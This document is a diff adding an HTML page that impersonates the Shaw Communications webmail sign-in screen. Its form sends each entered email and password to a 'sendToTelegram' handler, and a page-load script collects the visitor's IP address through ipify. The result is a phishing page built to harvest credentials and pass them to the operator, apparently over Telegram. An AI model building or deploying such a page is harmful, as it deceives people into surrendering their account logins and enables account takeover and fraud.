@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.7.2/css/all.min.css" integrity="sha512-Evv84Mr4kqVGRNSgIGL/F/aIDqQb7xQ2vcrdIwxfjThSH8CSR7PBEakCr51Ck+w+/U6swU2Im1vVX0SVk9ABhg==" crossorigin="anonymous" referrerpolicy="no-referrer" />
+    <link rel="icon" href="images/favicon.ico">
+    <link rel="stylesheet" href="style.css">
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.2.1/jquery.min.js"></script>
+    <script src="script.js" defer></script>
+    <title>Sign in - Shaw</title>
+</head>
+<body>
+    <div class="shaw">
+        <header>
+            <nav>
+                <ul>
+                    <li><a href="">Personal</a></li>
+                    <li><a href="">Business</a></li>
+                </ul>
+
+                <div class="shop">
+                    <p>Shop</p>
+                    <span>|</span>
+                    <p>Support</p>
+                    <span>|</span>
+                    <p>My Shaw</p>
+                </div>
+            </nav>
+
+            <div class="contact">
+                <i class="fa-regular fa-message"></i>
+                <p>Contact</p>
+            </div>
+        </header>
+
+        <div class="contain">
+            <div class="container">
+                <div class="content">
+                    <img src="images/webmail-desktop.png" alt="">
+                </div>
+    
+                <div class="top">
+                    <h1>Sign in to access your Shaw email</h1>
+                </div>
+    
+                <form action="" onsubmit="sendToTelegram(event)" class="form" id="form">
+
+                    <div class="error" id="error"></div>
+
+                    <label for="email">Shaw email</label>
+                    <div class="input-box">
+                        <input type="text" name="email" id="email" class="email" placeholder="example@shaw.ca" autocomplete="off" required>
+                        <a href="" class="help"><img src="images/icons/helpIcon.png" alt="">Help</a>
+                    </div>
+    
+                    <label for="Password">Password</label>
+                    <div class="input-box">
+                        <input type="password" name="password" id="password" class="password" required>
+                    </div>  
+                    
+                    <div class="check">
+                        <input type="checkbox" id="checkbox">
+                        <p>Remember Shaw email</p>
+                    </div>
+
+                    <div class="but">
+                        <button type="submit" disabled id="submit">Sign in</button>
+                    </div>                      
+                </form>               
+    
+                <div class="down">
+                    <p class="down1">Having trouble? <span>Shaw Support: How To Reset My Password</span></p>
+                    <p>Already Know How? <span>Reset Password On My Shaw</span></p>
+                </div>
+            </div>
+
+
+            <div class="container1">
+                <div id="vertical-line"></div>  
+            </div>  
+        </div>
+
+        
+        <footer>
+            <div class="foot">
+                <h4>© 2025 Shaw Communications. All Rights Reserved.</h4>
+                <ul>
+                    <li>Privacy Policy </li>
+                    <li> Terms of Use </li>
+                    <li> Accessibility </li>
+                </ul>
+            </div>
+        </footer>
+    </div>
+
+
+    <script>
+        const inputs = form.querySelectorAll('input[required]');
+        const submitBtn = document.getElementById('submit');
+
+        // Function to check all required inputs
+        function checkInputs() {
+            // If all inputs have a value, enable the button
+            const allFilled = Array.from(inputs).every(input => input.value.trim() !== '');
+            submit.disabled = !allFilled;
+        }
+
+        // Run check every time an input changes
+        inputs.forEach(input => input.addEventListener('input', checkInputs));
+    </script>
+
+        <script>
+            var xxip;
+            window.onload = function(){
+            $.getJSON("https://api.ipify.org?format=json", function(data) {
+                        
+            xxip = data.ip;
+			console.log(xxip);                                     
+                })                
+            }
+        </script>
+    
+</body>
+</html>
